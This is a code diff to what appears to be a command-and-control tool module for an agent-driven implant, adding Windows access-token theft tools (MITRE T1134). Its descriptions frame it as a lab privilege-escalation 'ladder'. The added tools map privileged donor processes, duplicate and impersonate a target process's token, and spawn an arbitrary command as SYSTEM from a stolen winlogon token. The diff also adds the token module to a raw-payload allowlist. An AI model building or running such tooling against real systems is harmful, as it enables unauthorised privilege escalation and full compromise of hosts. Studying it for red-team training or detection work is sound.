@@ -584,10 +584,42 @@ def t_file_download(remote_path: str, local_path: str):
         return {"status": "error", "message": f"decode/write failed: {exc}"}
 
 
+# ── Token theft (T1134) — the ladder's TOP rung, elevated-agent only ──
+
+@tool("token_posture", "Ask the agent what its CURRENT token can actually do: "
+      "identity, elevation, whether SeDebugPrivilege / SeImpersonatePrivilege "
+      "are held, and every process with its owner user — the donor-token map "
+      "for T1134. SYSTEM donors (winlogon, services) only reachable once an "
+      "elevation rung ran (UAC vector or T1078 runas).", {})
+def t_token_posture():
+    return {"whoami": _send("token", {"action": "whoami"}),
+            "processes": _send("token", {"action": "list"})}
+
+
+@tool("token_theft_demo", "Duplicate target pid's access token and briefly "
+      "impersonate it to PROVE theft (auto-reverts unless persist). "
+      "MITRE T1134. From a standard foothold this fails with an error naming "
+      "the exact missing privilege — that refusal is the lesson, not a bug.",
+      {"pid": "int, donor process (e.g. winlogon.exe pid from token_posture)",
+       "persist": "bool, keep impersonation on the handler thread; default false"})
+def t_token_theft_demo(pid: int, persist=False):
+    keep = str(persist).lower() in ("1", "true", "yes")
+    return _send("token", {"action": "steal", "pid": int(pid), "persist": keep})
+
+
+@tool("token_spawn_as", "Create a process carrying the DONOR token "
+      "(T1134.002 CreateProcessWithTokenW): steal winlogon/SYSTEM token -> "
+      "spawn child as SYSTEM. Requires an elevated agent; refusal errors "
+      "state which privilege is missing.",
+      {"pid": "int, donor process", "cmd": "string, child command line"})
+def t_token_spawn_as(pid: int, cmd: str):
+    return _send("token", {"action": "spawn", "pid": int(pid), "cmd": str(cmd)})
+
+
 # ── Raw (allowlisted) ────────────────────────────────────────────────
 
 RAW_ALLOWED = {"ssh", "rdp", "registry", "activity", "notify", "shell",
-               "pivot", "recon", "boot"}
+               "pivot", "recon", "boot", "token"}
 
 
 @tool("raw", "Send any module/action payload verbatim (allowlisted modules only).",
